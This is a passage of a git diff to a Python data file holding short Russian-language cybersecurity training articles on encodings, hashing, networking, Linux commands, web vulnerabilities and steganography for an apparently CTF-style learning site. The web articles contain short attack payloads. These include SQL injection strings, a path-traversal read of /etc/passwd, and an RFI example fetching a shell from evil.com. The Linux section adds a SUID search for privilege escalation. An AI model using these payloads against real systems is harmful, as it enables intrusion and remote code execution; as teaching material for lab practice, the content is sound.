@@ -8,73 +8,81 @@ LEARNING_CATEGORIES = [
     {
         "id": "basics",
         "title": "🔰 Основы кибербезопасности",
-        "description": "Базовые понятия: CIA Triad, типы хакеров, модели угроз",
+        "description": "CIA Triad, типы хакеров, атаки, защита, порты",
         "icon": "🔰",
-        "article_count": 4
+        "article_count": 10
     },
     {
         "id": "crypto",
         "title": "🔐 Криптография",
-        "description": "Шифрование, хеширование, кодирование: Base64, ROT13, AES, RSA",
+        "description": "Base64, ROT13, Hex, MD5, SHA, AES, RSA, XOR, Morse",
         "icon": "🔐",
-        "article_count": 5
+        "article_count": 10
     },
     {
         "id": "web",
         "title": "🌐 Веб-уязвимости",
-        "description": "SQLi, XSS, CSRF, File Inclusion, Directory Traversal",
+        "description": "SQLi, XSS, CSRF, LFI/RFI, File Upload, HTTP коды",
         "icon": "🌐",
-        "article_count": 4
+        "article_count": 10
     },
     {
         "id": "network",
         "title": "📡 Сетевые технологии",
-        "description": "TCP/IP, DNS, порты, протоколы, OSI модель",
+        "description": "TCP/IP, DNS, порты, протоколы, Nmap, Wireshark",
         "icon": "📡",
-        "article_count": 3
+        "article_count": 10
     },
     {
         "id": "linux",
         "title": "🐧 Linux для хакеров",
-        "description": "Команды, права, bash-скрипты, автоматизация",
+        "description": "Команды, права, bash, автоматизация, сеть",
         "icon": "🐧",
-        "article_count": 3
+        "article_count": 10
     },
     {
         "id": "steganography",
         "title": "🖼 Стеганография",
-        "description": "Скрытие данных в изображениях, аудио, тексте",
+        "description": "LSB, steghide, zsteg, аудио, форматы файлов",
         "icon": "🖼",
-        "article_count": 2
+        "article_count": 8
     },
     {
         "id": "reverse",
         "title": "🔧 Reverse Engineering",
-        "description": "Анализ бинарных файлов, дизассемблирование, отладка",
+        "description": "Ghidra, IDA, ассемблер, регистры, уязвимости",
         "icon": "🔧",
-        "article_count": 2
+        "article_count": 8
     },
     {
         "id": "osint",
         "title": "🔍 OSINT",
-        "description": "Поиск информации в открытых источниках",
+        "description": "Google Dorks, Shodan, ExifTool, WHOIS, соцсети",
         "icon": "🔍",
-        "article_count": 3
+        "article_count": 8
+    },
+    {
+        "id": "forensics",
+        "title": "🔬 Форензика",
+        "description": "Сигнатуры, file carving, память, диски, инструменты",
+        "icon": "🔬",
+        "article_count": 8
     }
 ]
 
 ARTICLES = {
+    # ==================== ОСНОВЫ (10 статей) ====================
     "basics_cia_triad": {
         "id": "basics_cia_triad",
         "category": "basics",
         "title": "CIA Triad — три кита безопасности",
         "short_description": "Конфиденциальность, целостность, доступность",
-        "reading_time": 7,
+        "reading_time": 8,
         "difficulty": "Легко",
         "content": """
 # CIA Triad — три кита безопасности
 
-CIA Triad — это три главных принципа информационной безопасности.
+CIA Triad — три главных принципа информационной безопасности.
 
 | Принцип | Простыми словами |
 |---------|-----------------|
@@ -84,25 +92,25 @@ CIA Triad — это три главных принципа информацио
 
 ## Конфиденциальность
 
-Данные должны видеть только те, кому разрешено.
+Защита данных от несанкционированного доступа.
 
-**Методы защиты:** шифрование (AES, RSA), двухфакторная аутентификация.
+**Методы:** шифрование (AES, RSA), двухфакторная аутентификация, права доступа.
 
 ## Целостность
 
-Данные нельзя незаметно изменить.
+Гарантия, что данные не изменены.
 
-**Методы защиты:** хеш-суммы (MD5, SHA-256), цифровые подписи.
+**Методы:** хеш-суммы (MD5, SHA-256), цифровые подписи, контроль версий.
 
 ## Доступность
 
-Данные должны быть доступны, когда нужны.
+Данные доступны, когда нужны.
 
-**Методы защиты:** резервные копии, балансировка нагрузки.
+**Методы:** резервные копии, балансировка нагрузки, защита от DDoS.
 
 ## Практика
 
-Зайди в комнату «Основы кибербезопасности».
+Зайди в комнату «Основы кибербезопасности» — 40 заданий!
 """
     },
     "basics_hackers": {
@@ -110,20 +118,20 @@ CIA Triad — это три главных принципа информацио
         "category": "basics",
         "title": "Типы хакеров",
         "short_description": "White Hat, Black Hat, Grey Hat",
-        "reading_time": 6,
+        "reading_time": 7,
         "difficulty": "Легко",
         "content": """
 # Типы хакеров
 
-| Тип | Легальность |
-|-----|-------------|
-| White Hat | Законно |
-| Black Hat | Незаконно |
-| Grey Hat | Спорно |
+| Тип | Легальность | Кто это |
+|-----|-------------|---------|
+| White Hat | Законно | Пентестеры, баг-баунти |
+| Black Hat | Незаконно | Взломщики |
+| Grey Hat | Спорно | На грани |
 
 ## White Hat
 
-Тестируют системы с разрешения. Баг-баунти охотники, пентестеры.
+Работают с разрешения. Ищут уязвимости за деньги.
 
 ## Black Hat
 
@@ -138,15 +146,15 @@ CIA Triad — это три главных принципа информацио
 Зайди в комнату «Основы кибербезопасности».
 """
     },
-    "basics_osi_model": {
-        "id": "basics_osi_model",
+    "basics_osi": {
+        "id": "basics_osi",
         "category": "basics",
-        "title": "Модель OSI — 7 уровней",
-        "short_description": "Понимание сетевой модели",
+        "title": "Модель OSI",
+        "short_description": "7 уровней сетевой модели",
         "reading_time": 8,
         "difficulty": "Средне",
         "content": """
-# Модель OSI
+# Модель OSI — 7 уровней
 
 | # | Уровень | Протоколы |
 |---|---------|-----------|
@@ -163,65 +171,219 @@ CIA Triad — это три главных принципа информацио
 Пройди комнату «Сетевые технологии».
 """
     },
-    "basics_common_ports": {
-        "id": "basics_common_ports",
+    "basics_ports": {
+        "id": "basics_ports",
         "category": "basics",
         "title": "Порты, которые должен знать каждый",
         "short_description": "Основные порты",
-        "reading_time": 5,
+        "reading_time": 6,
         "difficulty": "Легко",
         "content": """
 # Порты
 
 | Порт | Протокол | Назначение |
 |------|----------|------------|
-| 21 | FTP | Файлы |
 | 22 | SSH | Удалённый доступ |
 | 80 | HTTP | Веб |
 | 443 | HTTPS | Веб с шифрованием |
 | 3306 | MySQL | База данных |
-| 3389 | RDP | Рабочий стол |
 
 ## Проверка порта
 
-Linux: nc -zv localhost 22
+**Linux:**
 
-Windows: Test-NetConnection localhost -Port 22
+    nc -zv localhost 22
+
+**Windows:**
+
+    Test-NetConnection localhost -Port 22
 
 ## Практика
 
 Пройди комнату «Сетевые технологии».
 """
     },
-    "crypto_base64": {
-        "id": "crypto_base64",
-        "category": "crypto",
-        "title": "Base64 — кодирование, не шифрование",
-        "short_description": "Как работает Base64",
-        "reading_time": 8,
+    "basics_phishing": {
+        "id": "basics_phishing",
+        "category": "basics",
+        "title": "Фишинг — как распознать",
+        "short_description": "Поддельные письма и сайты",
+        "reading_time": 6,
         "difficulty": "Легко",
         "content": """
-# Base64
+# Фишинг
 
-Base64 — способ представить бинарные данные в виде текста.
+Атака, когда злоумышленник выдаёт себя за доверенную организацию.
 
-**Важно:** это КОДИРОВАНИЕ, а НЕ ШИФРОВАНИЕ.
+## Признаки
+
+- Подозрительный адрес
+- Ошибки в тексте
+- Срочные требования
+- Поддельные ссылки
+
+## Практика
+
+Зайди в комнату «Основы кибербезопасности».
+"""
+    },
+    "basics_ransomware": {
+        "id": "basics_ransomware",
+        "category": "basics",
+        "title": "Ransomware",
+        "short_description": "Вирусы-вымогатели",
+        "reading_time": 7,
+        "difficulty": "Средне",
+        "content": """
+# Ransomware
+
+Вредоносное ПО, шифрующее файлы за выкуп.
 
 ## Примеры
 
-Hello → SGVsbG8=
+- WannaCry (2017)
+- NotPetya (2017)
+- LockBit (2022-2024)
 
-CyberLab → Q3liZXJMYWI=
+## Практика
 
-## Команды
+Зайди в комнату «Основы кибербезопасности».
+"""
+    },
+    "basics_social_engineering": {
+        "id": "basics_social_engineering",
+        "category": "basics",
+        "title": "Социальная инженерия",
+        "short_description": "Атаки через психологию",
+        "reading_time": 6,
+        "difficulty": "Легко",
+        "content": """
+# Социальная инженерия
 
-Linux: echo -n "Hello" | base64
+Атаки через психологию.
 
-Linux декод: echo "SGVsbG8=" | base64 -d
+## Методы
 
-Windows: [Convert]::ToBase64String([System.Text.Encoding]::UTF8.GetBytes("Hello"))
+- Pretexting — выдуманная история
+- Baiting — заражённая флешка
+- Tailgating — проход за сотрудником
 
-Python: import base64; base64.b64encode(b"Hello")
+## Практика
+
+Зайди в комнату «Основы кибербезопасности».
+"""
+    },
+    "basics_ddos": {
+        "id": "basics_ddos",
+        "category": "basics",
+        "title": "DDoS-атаки",
+        "short_description": "Отказ в обслуживании",
+        "reading_time": 7,
+        "difficulty": "Средне",
+        "content": """
+# DDoS
+
+Заваливание сервера запросами.
+
+## Защита
+
+Cloudflare, rate limiting, балансировка.
+
+## Практика
+
+Зайди в комнату «Основы кибербезопасности».
+"""
+    },
+    "basics_vpn": {
+        "id": "basics_vpn",
+        "category": "basics",
+        "title": "VPN и прокси",
+        "short_description": "Анонимность в сети",
+        "reading_time": 6,
+        "difficulty": "Легко",
+        "content": """
+# VPN и прокси
+
+## VPN
+
+Шифрует весь трафик через туннель.
+
+## Прокси
+
+Посредник между тобой и интернетом.
+
+## Практика
+
+Зайди в комнату «Основы кибербезопасности».
+"""
+    },
+    "basics_passwords": {
+        "id": "basics_passwords",
+        "category": "basics",
+        "title": "Безопасные пароли",
+        "short_description": "Как создавать и хранить пароли",
+        "reading_time": 7,
+        "difficulty": "Легко",
+        "content": """
+# Безопасные пароли
+
+## Правила
+
+- Минимум 12 символов
+- Буквы, цифры, спецсимволы
+- Не использовать словарные слова
+- Уникальный для каждого сайта
+
+## Менеджеры паролей
+
+Bitwarden, KeePass, 1Password.
+
+## Практика
+
+Зайди в комнату «Основы кибербезопасности».
+"""
+    },
+
+    # ==================== КРИПТОГРАФИЯ (10 статей) ====================
+    "crypto_base64": {
+        "id": "crypto_base64",
+        "category": "crypto",
+        "title": "Base64 — полный гайд",
+        "short_description": "Кодирование и декодирование",
+        "reading_time": 12,
+        "difficulty": "Легко",
+        "content": """
+# Base64 — полный гайд
+
+## КОДИРОВАНИЕ
+
+**Linux:**
+
+    echo -n "Hello" | base64
+
+**Windows PowerShell:**
+
+    [Convert]::ToBase64String([System.Text.Encoding]::UTF8.GetBytes("Hello"))
+
+**Python:**
+
+    import base64
+    encoded = base64.b64encode(b"Hello").decode()
+
+## ДЕКОДИРОВАНИЕ
+
+**Linux:**
+
+    echo "SGVsbG8=" | base64 -d
+
+**Windows PowerShell:**
+
+    [System.Text.Encoding]::UTF8.GetString([Convert]::FromBase64String("SGVsbG8="))
+
+**Python:**
+
+    import base64
+    decoded = base64.b64decode("SGVsbG8=").decode()
 
 ## Практика
 
@@ -231,30 +393,53 @@ Python: import base64; base64.b64encode(b"Hello")
     "crypto_rot13": {
         "id": "crypto_rot13",
         "category": "crypto",
-        "title": "ROT13 — шифр сдвига на 13",
-        "short_description": "Простой шифр",
-        "reading_time": 5,
+        "title": "ROT13",
+        "short_description": "Шифр сдвига на 13",
+        "reading_time": 6,
         "difficulty": "Легко",
         "content": """
 # ROT13
 
-ROT13 заменяет букву на букву через 13 позиций.
+**Linux:**
 
-## Примеры
+    echo "Hello" | tr 'A-Za-z' 'N-ZA-Mn-za-m'
 
-Hello → Uryyb
+**Python:**
 
-CyberLab → PloreYnO
-
-## Команды
-
-Linux: echo "Uryyb" | tr 'A-Za-z' 'N-ZA-Mn-za-m'
-
-Python: import codecs; codecs.decode("Uryyb", "rot_13")
+    import codecs
+    codecs.encode("Hello", "rot_13")
 
 ## Практика
 
 Расшифруй: PloreYnO vf pbby!
+"""
+    },
+    "crypto_hex": {
+        "id": "crypto_hex",
+        "category": "crypto",
+        "title": "Hex",
+        "short_description": "Шестнадцатеричное кодирование",
+        "reading_time": 8,
+        "difficulty": "Легко",
+        "content": """
+# Hex
+
+**Linux кодирование:**
+
+    echo -n "Hello" | xxd -p
+
+**Linux декодирование:**
+
+    echo "48656c6c6f" | xxd -r -p
+
+**Python:**
+
+    "Hello".encode().hex()
+    bytes.fromhex("48656c6c6f").decode()
+
+## Практика
+
+Расшифруй: 666c61677b6865785f69735f66756e7d
 """
     },
     "crypto_hash": {
@@ -262,12 +447,10 @@ Python: import codecs; codecs.decode("Uryyb", "rot_13")
         "category": "crypto",
         "title": "Хеширование",
         "short_description": "MD5, SHA-1, SHA-256",
-        "reading_time": 9,
+        "reading_time": 10,
         "difficulty": "Средне",
         "content": """
 # Хеширование
-
-Хеш — «отпечаток» данных.
 
 | Алгоритм | Безопасность |
 |----------|-------------|
@@ -275,42 +458,46 @@ Python: import codecs; codecs.decode("Uryyb", "rot_13")
 | SHA-1 | Взломан |
 | SHA-256 | Безопасен |
 
-## Пример
+**Linux:**
 
-MD5("password") = 5f4dcc3b5aa765d61d8327deb882cf99
+    echo -n "password" | md5sum
+    echo -n "password" | sha256sum
 
-## Команды
+**Python:**
 
-Linux: echo -n "password" | md5sum
-
-Windows: Get-FileHash -Algorithm SHA256 file.txt
-
-Python: import hashlib; hashlib.md5(b"password").hexdigest()
+    import hashlib
+    hashlib.md5(b"password").hexdigest()
 
 ## Практика
 
-Найди исходную строку для MD5: 5f4dcc3b5aa765d61d8327deb882cf99
+Найди исходник для MD5: 5f4dcc3b5aa765d61d8327deb882cf99
 """
     },
     "crypto_caesar": {
         "id": "crypto_caesar",
         "category": "crypto",
         "title": "Шифр Цезаря",
-        "short_description": "Классический шифр сдвига",
-        "reading_time": 6,
+        "short_description": "Шифр сдвига",
+        "reading_time": 10,
         "difficulty": "Легко",
         "content": """
 # Шифр Цезаря
 
-Заменяет букву на букву со сдвигом на N позиций.
+**Linux:**
 
-## Пример (сдвиг 3)
+    echo "HELLO" | tr 'A-Za-z' 'D-ZA-Cd-za-c'
 
-HELLO → KHOOR
+**Python:**
 
-## Команды
-
-Linux: echo "KHOOR" | tr 'A-Za-z' 'X-ZA-Wx-za-w'
+    def caesar(text, shift):
+        result = ""
+        for char in text:
+            if char.isalpha():
+                base = ord('A') if char.isupper() else ord('a')
+                result += chr((ord(char) - base + shift) % 26 + base)
+            else:
+                result += char
+        return result
 
 ## Практика
 
@@ -321,56 +508,142 @@ Linux: echo "KHOOR" | tr 'A-Za-z' 'X-ZA-Wx-za-w'
         "id": "crypto_aes_rsa",
         "category": "crypto",
         "title": "AES и RSA",
-        "short_description": "Симметричное и асимметричное",
-        "reading_time": 10,
+        "short_description": "Современное шифрование",
+        "reading_time": 12,
         "difficulty": "Сложно",
         "content": """
 # AES и RSA
 
-## AES (симметричное)
+## AES
 
-Один ключ для шифрования и расшифровки. Быстрый.
+Симметричное шифрование. Один ключ.
 
-## RSA (асимметричное)
+## RSA
 
-Пара ключей: публичный и приватный. Медленный.
-
-## Гибрид
-
-RSA шифрует ключ AES, AES шифрует данные.
+Асимметричное. Пара ключей.
 
 ## Практика
 
 Пройди комнату «Криптография».
 """
     },
+    "crypto_base32": {
+        "id": "crypto_base32",
+        "category": "crypto",
+        "title": "Base32",
+        "short_description": "Кодирование Base32",
+        "reading_time": 6,
+        "difficulty": "Средне",
+        "content": """
+# Base32
+
+**Linux:**
+
+    echo -n "Hello" | base32
+
+**Python:**
+
+    import base64
+    base64.b32encode(b"Hello")
+
+## Практика
+
+Расшифруй: JBSWY3DPEBLW64TMMQQQ====
+"""
+    },
+    "crypto_xor": {
+        "id": "crypto_xor",
+        "category": "crypto",
+        "title": "XOR шифрование",
+        "short_description": "Исключающее ИЛИ",
+        "reading_time": 8,
+        "difficulty": "Средне",
+        "content": """
+# XOR шифрование
+
+    A XOR B = C
+    C XOR B = A
+
+**Python:**
+
+    def xor(text, key):
+        return ''.join(chr(ord(c) ^ ord(key[i % len(key)])) for i, c in enumerate(text))
+
+## Практика
+
+Расшифруй XOR с ключом 'key': 0400001d1a1c
+"""
+    },
+    "crypto_morse": {
+        "id": "crypto_morse",
+        "category": "crypto",
+        "title": "Азбука Морзе",
+        "short_description": "Классический код",
+        "reading_time": 5,
+        "difficulty": "Легко",
+        "content": """
+# Азбука Морзе
+
+    SOS → ... --- ...
+    HELLO → .... . .-.. .-.. ---
+
+## Практика
+
+Расшифруй: ..-. .-.. .- --. -.--. -- --- .-. ... . -.--.-
+"""
+    },
+    "crypto_combined": {
+        "id": "crypto_combined",
+        "category": "crypto",
+        "title": "Комбинированные шифры",
+        "short_description": "Многослойное кодирование",
+        "reading_time": 10,
+        "difficulty": "Сложно",
+        "content": """
+# Комбинированные шифры
+
+Часто флаги кодируют несколько раз.
+
+## Пример
+
+Base64 → ROT13 → Hex
+
+**Решение:**
+
+1. Сначала Hex → текст
+2. Потом ROT13
+3. Потом Base64
+
+## Практика
+
+Расшифруй: Сначала ROT13, потом Base64: U3ludCB2ZiBncnJldA==
+"""
+    },
+
+    # ==================== ВЕБ (10 статей) ====================
     "web_sqli": {
         "id": "web_sqli",
         "category": "web",
         "title": "SQL Injection",
         "short_description": "Основы SQL-инъекций",
-        "reading_time": 8,
+        "reading_time": 12,
         "difficulty": "Средне",
         "content": """
 # SQL Injection
 
-SQLi — внедрение SQL-кода в запрос.
+Внедрение SQL-кода в запрос.
 
 ## Пример
 
-SELECT * FROM users WHERE id = 1 OR 1=1
+    SELECT * FROM users WHERE id = 1 OR 1=1
 
 ## Обход авторизации
 
-' OR '1'='1' --
-
-## Защита
-
-Параметризованные запросы, WAF.
+    ' OR '1'='1' --
 
 ## Практика
 
-DVWA → SQL Injection → 1' OR '1'='1
+DVWA → SQL Injection
 """
     },
     "web_xss": {
@@ -378,24 +651,16 @@ DVWA → SQL Injection → 1' OR '1'='1
         "category": "web",
         "title": "XSS",
         "short_description": "Межсайтовый скриптинг",
-        "reading_time": 7,
+        "reading_time": 8,
         "difficulty": "Средне",
         "content": """
 # XSS
-
-Внедрение JavaScript на страницу.
-
-## Типы
 
 | Тип | Описание |
 |-----|----------|
 | Reflected | Сразу |
 | Stored | Сохраняется |
 | DOM-based | В JavaScript |
-
-## Пример
-
-<script>alert('XSS')</script>
 
 ## Практика
 
@@ -414,10 +679,6 @@ DVWA → XSS (Reflected)
 
 Заставляет пользователя выполнить нежелательное действие.
 
-## Защита
-
-CSRF-токены, SameSite cookie.
-
 ## Практика
 
 DVWA → CSRF
@@ -433,23 +694,138 @@ DVWA → CSRF
         "content": """
 # Загрузка файлов
 
-Можно загрузить PHP-shell на сервер.
-
-## Защита
-
-Проверять расширение, переименовывать файлы.
+Можно загрузить PHP-shell.
 
 ## Практика
 
 DVWA → File Upload
 """
     },
+    "web_directory_traversal": {
+        "id": "web_directory_traversal",
+        "category": "web",
+        "title": "Directory Traversal",
+        "short_description": "Чтение файлов",
+        "reading_time": 7,
+        "difficulty": "Средне",
+        "content": """
+# Directory Traversal
+
+    ../../../../etc/passwd
+
+## Практика
+
+DVWA → File Inclusion
+"""
+    },
+    "web_lfi_rfi": {
+        "id": "web_lfi_rfi",
+        "category": "web",
+        "title": "LFI и RFI",
+        "short_description": "Включение файлов",
+        "reading_time": 8,
+        "difficulty": "Сложно",
+        "content": """
+# LFI и RFI
+
+**LFI:** ?page=../../etc/passwd
+
+**RFI:** ?page=http://evil.com/shell.txt
+
+## Практика
+
+DVWA → File Inclusion
+"""
+    },
+    "web_http_codes": {
+        "id": "web_http_codes",
+        "category": "web",
+        "title": "HTTP коды ответов",
+        "short_description": "Все основные коды",
+        "reading_time": 8,
+        "difficulty": "Легко",
+        "content": """
+# HTTP коды
+
+| Код | Значение |
+|-----|----------|
+| 200 | OK |
+| 301 | Moved Permanently |
+| 403 | Forbidden |
+| 404 | Not Found |
+| 500 | Internal Server Error |
+| 503 | Service Unavailable |
+
+## Практика
+
+Зайди в комнату «Веб-уязвимости».
+"""
+    },
+    "web_cookies": {
+        "id": "web_cookies",
+        "category": "web",
+        "title": "Cookies и сессии",
+        "short_description": "Хранение состояния",
+        "reading_time": 6,
+        "difficulty": "Легко",
+        "content": """
+# Cookies
+
+Маленькие файлы для хранения сессии.
+
+## Флаги
+
+- HttpOnly — защита от XSS
+- Secure — только HTTPS
+- SameSite — защита от CSRF
+
+## Практика
+
+Зайди в комнату «Веб-уязвимости».
+"""
+    },
+    "web_csp": {
+        "id": "web_csp",
+        "category": "web",
+        "title": "Content Security Policy",
+        "short_description": "Защита от XSS",
+        "reading_time": 6,
+        "difficulty": "Средне",
+        "content": """
+# CSP
+
+Заголовок, ограничивающий источники скриптов.
+
+## Практика
+
+Зайди в комнату «Веб-уязвимости».
+"""
+    },
+    "web_https": {
+        "id": "web_https",
+        "category": "web",
+        "title": "HTTPS и SSL/TLS",
+        "short_description": "Шифрование трафика",
+        "reading_time": 7,
+        "difficulty": "Средне",
+        "content": """
+# HTTPS и SSL/TLS
+
+HTTPS = HTTP + шифрование (TLS).
+
+## Практика
+
+Зайди в комнату «Веб-уязвимости».
+"""
+    },
+
+    # ==================== СЕТИ (10 статей) ====================
     "network_osi": {
         "id": "network_osi",
         "category": "network",
         "title": "Модель OSI",
         "short_description": "7 уровней",
-        "reading_time": 6,
+        "reading_time": 8,
         "difficulty": "Средне",
         "content": """
 # Модель OSI
@@ -459,7 +835,6 @@ DVWA → File Upload
 | 7 | Прикладной | HTTP, DNS |
 | 4 | Транспортный | TCP, UDP |
 | 3 | Сетевой | IP, ICMP |
-| 1 | Физический | USB |
 
 ## Практика
 
@@ -476,13 +851,9 @@ DVWA → File Upload
         "content": """
 # DNS
 
-DNS преобразует домены в IP-адреса.
+**Linux:** nslookup google.com
 
-## Команды
-
-Linux: nslookup google.com
-
-Windows: Resolve-DnsName google.com
+**Windows:** Resolve-DnsName google.com
 
 ## Практика
 
@@ -503,50 +874,173 @@ Windows: Resolve-DnsName google.com
 |----------|-----|-----|
 | Надёжность | Да | Нет |
 | Скорость | Медленнее | Быстрее |
-| Соединение | Устанавливает | Нет |
 
 ## Практика
 
 Пройди комнату «Сетевые технологии».
 """
     },
+    "network_ports": {
+        "id": "network_ports",
+        "category": "network",
+        "title": "Порты",
+        "short_description": "Основные порты",
+        "reading_time": 6,
+        "difficulty": "Легко",
+        "content": """
+# Порты
+
+| Порт | Протокол |
+|------|----------|
+| 22 | SSH |
+| 80 | HTTP |
+| 443 | HTTPS |
+| 3306 | MySQL |
+
+## Практика
+
+Пройди комнату «Сетевые технологии».
+"""
+    },
+    "network_nmap": {
+        "id": "network_nmap",
+        "category": "network",
+        "title": "Nmap",
+        "short_description": "Сканер портов",
+        "reading_time": 12,
+        "difficulty": "Средне",
+        "content": """
+# Nmap
+
+    nmap -sV target
+    nmap -sS target
+    nmap -A target
+
+## Практика
+
+Просканируй DVWA.
+"""
+    },
+    "network_wireshark": {
+        "id": "network_wireshark",
+        "category": "network",
+        "title": "Wireshark",
+        "short_description": "Анализ трафика",
+        "reading_time": 10,
+        "difficulty": "Средне",
+        "content": """
+# Wireshark
+
+Инструмент для анализа сетевого трафика.
+
+## Фильтры
+
+    http
+    tcp.port == 80
+    dns
+
+## Практика
+
+Проанализируй трафик.
+"""
+    },
+    "network_ip": {
+        "id": "network_ip",
+        "category": "network",
+        "title": "IP-адреса",
+        "short_description": "IPv4 и IPv6",
+        "reading_time": 7,
+        "difficulty": "Легко",
+        "content": """
+# IP-адреса
+
+## IPv4
+
+32 бита, 4 октета: 192.168.1.1
+
+## IPv6
+
+128 бит: 2001:db8::1
+
+## Практика
+
+Пройди комнату «Сетевые технологии».
+"""
+    },
+    "network_subnet": {
+        "id": "network_subnet",
+        "category": "network",
+        "title": "Подсети и маски",
+        "short_description": "CIDR, маски",
+        "reading_time": 8,
+        "difficulty": "Сложно",
+        "content": """
+# Подсети
+
+| CIDR | Маска |
+|------|-------|
+| /24 | 255.255.255.0 |
+| /16 | 255.255.0.0 |
+
+## Практика
+
+Пройди комнату «Сетевые технологии».
+"""
+    },
+    "network_dhcp": {
+        "id": "network_dhcp",
+        "category": "network",
+        "title": "DHCP",
+        "short_description": "Раздача IP-адресов",
+        "reading_time": 5,
+        "difficulty": "Легко",
+        "content": """
+# DHCP
+
+Протокол для автоматической раздачи IP-адресов.
+
+## Практика
+
+Пройди комнату «Сетевые технологии».
+"""
+    },
+    "network_arp": {
+        "id": "network_arp",
+        "category": "network",
+        "title": "ARP",
+        "short_description": "IP в MAC",
+        "reading_time": 5,
+        "difficulty": "Средне",
+        "content": """
+# ARP
+
+Преобразует IP-адреса в MAC-адреса.
+
+## Практика
+
+Пройди комнату «Сетевые технологии».
+"""
+    },
+
+    # ==================== LINUX (10 статей) ====================
     "linux_commands": {
         "id": "linux_commands",
         "category": "linux",
-        "title": "Команды Linux",
-        "short_description": "Основные команды",
-        "reading_time": 8,
+        "title": "Основные команды",
+        "short_description": "Навигация, файлы, права",
+        "reading_time": 12,
         "difficulty": "Легко",
         "content": """
-# Команды Linux
+# Основные команды Linux
 
-## Навигация
-
-pwd — текущая директория
-
-ls -la — список файлов
-
-cd /path — перейти
-
-## Файлы
-
-cat file.txt — показать
-
-grep "text" file — поиск
-
-find / -name "*.txt" — найти
-
-## Права
-
-chmod 777 file — все права
-
-sudo command — от root
-
-## Сеть
-
-netstat -tulpn — порты
-
-nmap -sV target — сканирование
+    pwd
+    ls -la
+    cd /path
+    cat file.txt
+    grep "text" file
+    find / -name "*.txt"
+    chmod 777 file
+    sudo command
 
 ## Практика
 
@@ -558,12 +1052,10 @@ nmap -sV target — сканирование
         "category": "linux",
         "title": "Права доступа",
         "short_description": "chmod, chown, SUID",
-        "reading_time": 7,
+        "reading_time": 8,
         "difficulty": "Средне",
         "content": """
-# Права доступа Linux
-
-## Числа
+# Права доступа
 
 | Число | Права |
 |-------|-------|
@@ -571,16 +1063,6 @@ nmap -sV target — сканирование
 | 6 | rw- |
 | 5 | r-x |
 | 4 | r-- |
-
-## Примеры
-
-chmod 777 file — все права всем
-
-chmod 755 script.sh — rwx r-x r-x
-
-## SUID
-
-find / -perm -u=s -type f 2>/dev/null
 
 ## Практика
 
@@ -592,94 +1074,310 @@ find / -perm -u=s -type f 2>/dev/null
         "category": "linux",
         "title": "Bash-скрипты",
         "short_description": "Автоматизация",
-        "reading_time": 7,
+        "reading_time": 10,
         "difficulty": "Средне",
         "content": """
 # Bash-скрипты
 
-## Простой скрипт
-
-#!/bin/bash
-echo "Hello, CyberLab!"
-
-## Цикл
-
-for i in {1..10}; do echo $i; done
-
-## Условие
-
-if [ -f file.txt ]; then echo "exists"; fi
+    for i in {1..10}; do echo $i; done
+    if [ -f file.txt ]; then echo "exists"; fi
 
 ## Практика
 
 Пройди комнату «Linux для хакеров».
 """
     },
+    "linux_grep": {
+        "id": "linux_grep",
+        "category": "linux",
+        "title": "Grep",
+        "short_description": "Поиск текста",
+        "reading_time": 6,
+        "difficulty": "Легко",
+        "content": """
+# Grep
+
+    grep "pattern" file.txt
+    grep -r "pattern" /dir/
+    grep -i "pattern" file.txt
+
+## Практика
+
+Пройди комнату «Linux для хакеров».
+"""
+    },
+    "linux_find": {
+        "id": "linux_find",
+        "category": "linux",
+        "title": "Find",
+        "short_description": "Поиск файлов",
+        "reading_time": 6,
+        "difficulty": "Легко",
+        "content": """
+# Find
+
+    find / -name "*.txt"
+    find / -type f -mtime -1
+    find / -perm -u=s
+
+## Практика
+
+Пройди комнату «Linux для хакеров».
+"""
+    },
+    "linux_network": {
+        "id": "linux_network",
+        "category": "linux",
+        "title": "Сетевые команды",
+        "short_description": "netstat, ss, ifconfig",
+        "reading_time": 8,
+        "difficulty": "Средне",
+        "content": """
+# Сетевые команды
+
+    netstat -tulpn
+    ss -tulpn
+    ifconfig
+    ip addr
+
+## Практика
+
+Пройди комнату «Linux для хакеров».
+"""
+    },
+    "linux_ssh": {
+        "id": "linux_ssh",
+        "category": "linux",
+        "title": "SSH",
+        "short_description": "Удалённый доступ",
+        "reading_time": 7,
+        "difficulty": "Средне",
+        "content": """
+# SSH
+
+    ssh user@host
+    scp file.txt user@host:/path/
+
+## Практика
+
+Пройди комнату «Linux для хакеров».
+"""
+    },
+    "linux_suid": {
+        "id": "linux_suid",
+        "category": "linux",
+        "title": "SUID и повышение привилегий",
+        "short_description": "Поиск SUID",
+        "reading_time": 8,
+        "difficulty": "Сложно",
+        "content": """
+# SUID
+
+    find / -perm -u=s -type f 2>/dev/null
+
+## Практика
+
+Пройди комнату «Linux для хакеров».
+"""
+    },
+    "linux_cron": {
+        "id": "linux_cron",
+        "category": "linux",
+        "title": "Cron и автозадачи",
+        "short_description": "Планировщик задач",
+        "reading_time": 6,
+        "difficulty": "Средне",
+        "content": """
+# Cron
+
+    crontab -e
+    * * * * * command
+
+## Практика
+
+Пройди комнату «Linux для хакеров».
+"""
+    },
+    "linux_logs": {
+        "id": "linux_logs",
+        "category": "linux",
+        "title": "Логи",
+        "short_description": "Просмотр логов",
+        "reading_time": 6,
+        "difficulty": "Легко",
+        "content": """
+# Логи
+
+    tail -f /var/log/syslog
+    journalctl -xe
+
+## Практика
+
+Пройди комнату «Linux для хакеров».
+"""
+    },
+
+    # ==================== СТЕГАНОГРАФИЯ (8 статей) ====================
     "stego_lsb": {
         "id": "stego_lsb",
         "category": "steganography",
         "title": "LSB стеганография",
         "short_description": "Скрытие в изображениях",
-        "reading_time": 5,
+        "reading_time": 6,
         "difficulty": "Средне",
         "content": """
-# LSB стеганография
+# LSB
 
-Скрытие данных в наименее значимых битах.
+Скрытие в наименее значимых битах.
 
-## Инструменты
-
-zsteg image.png
-
-steghide extract -sf image.jpg
+    zsteg image.png
 
 ## Практика
 
-Скачай CTF-файл и найди флаг.
+Скачай CTF-файл.
+"""
+    },
+    "stego_steghide": {
+        "id": "stego_steghide",
+        "category": "steganography",
+        "title": "Steghide",
+        "short_description": "Инструмент для JPEG",
+        "reading_time": 6,
+        "difficulty": "Средне",
+        "content": """
+# Steghide
+
+    steghide embed -cf image.jpg -ef secret.txt
+    steghide extract -sf image.jpg
+
+## Практика
+
+Скачай CTF-файл.
+"""
+    },
+    "stego_zsteg": {
+        "id": "stego_zsteg",
+        "category": "steganography",
+        "title": "Zsteg",
+        "short_description": "Инструмент для PNG",
+        "reading_time": 5,
+        "difficulty": "Средне",
+        "content": """
+# Zsteg
+
+    zsteg image.png
+    zsteg -a image.png
